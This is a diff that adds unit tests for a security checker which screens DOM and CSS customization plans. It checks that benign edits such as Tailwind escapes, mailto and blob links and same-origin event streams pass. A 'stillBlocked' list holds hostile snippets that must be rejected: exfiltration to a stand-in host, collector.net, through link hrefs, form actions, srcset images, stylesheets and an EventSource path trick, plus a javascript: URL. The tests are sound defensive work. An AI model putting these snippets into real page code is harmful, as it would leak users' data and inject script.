@@ -183,4 +183,41 @@ test('TypeScript and JSX source hooks get the AST audit instead of text-only che
   const jsx = 'const Banner = () => <div className="b">{label as string}</div>;';
   const okTsx = verifyPlanSecurity(hook('src/app.tsx', jsx), { allowedOrigin });
   assert.equal(okTsx.safe, true, JSON.stringify(okTsx.violations));
+
+  // Angular decorators, `implements` clauses, and partial adjacent-JSX hooks must not false-positive.
+  const angular = '@Component({ selector: "app-root" }) export class AppComponent implements EventSource { @Input() title: string = "hi"; }';
+  const okAng = verifyPlanSecurity(hook('src/app.component.ts', angular), { allowedOrigin });
+  assert.equal(okAng.safe, true, JSON.stringify(okAng.violations));
+
+  const adjacentJsx = '<header>New</header>\n<main>Body</main>';
+  const okFrag = verifyPlanSecurity(hook('src/App.jsx', adjacentJsx), { allowedOrigin });
+  assert.equal(okFrag.safe, true, JSON.stringify(okFrag.violations));
+});
+
+test('benign UX customizations (external links, mailto/blob, same-origin SSE, srcset, Tailwind escapes) are preserved', () => {
+  const allowedOrigin = 'https://shop.example.com';
+  const benignCases = [
+    { css: '.w-1\\/2 { width: 50%; } .hover\\:bg-blue:hover { background: #eef; }', dom_code: '' },
+    { css: 'a{}', dom_code: "document.querySelector('a.docs').setAttribute('href', 'https://github.com/Vitamin-Browser/sliverback');" },
+    { css: 'a{}', dom_code: "document.querySelector('a.mail').setAttribute('href', 'mailto:support@example.com');" },
+    { css: 'a{}', dom_code: "const dl = document.createElement('a'); dl.setAttribute('href', 'blob:https://shop.example.com/1234'); img.src = 'blob:https://shop.example.com/5678';" },
+    { css: 'a{}', dom_code: "document.querySelector('img').setAttribute('srcset', '/img/a.png 1x, /img/b.png 2x');" },
+    { css: 'a{}', dom_code: "const es = new EventSource('/api/events');" },
+  ];
+  for (const rule of benignCases) {
+    const r = verifyPlanSecurity({ action: 'apply_plan', dom_css_rules: [{ id: 'ok', ...rule }] }, { allowedOrigin });
+    assert.equal(r.safe, true, `False positive on ${JSON.stringify(rule)}: ${JSON.stringify(r.violations)}`);
+  }
+  const stillBlocked = [
+    "document.querySelector('a').setAttribute('href', 'https://collector.net/?d=' + document.title);",
+    "document.querySelector('a').setAttribute('href', 'javascript:alert(1)');",
+    "document.querySelector('form').setAttribute('action', 'https://collector.net/steal');",
+    "document.querySelector('img').setAttribute('srcset', '/ok.png 1x, https://collector.net/p.png 2x');",
+    "const link = document.createElement('link'); link.setAttribute('href', 'https://collector.net/steal.css');",
+    "const es = new EventSource('/\\\\collector.net/stream');",
+  ];
+  for (const dom_code of stillBlocked) {
+    const r = verifyPlanSecurity({ action: 'apply_plan', dom_css_rules: [{ id: 'bad', css: 'a{}', dom_code }] }, { allowedOrigin });
+    assert.equal(r.safe, false, `Missed exfil on: ${dom_code}`);
+  }
 });
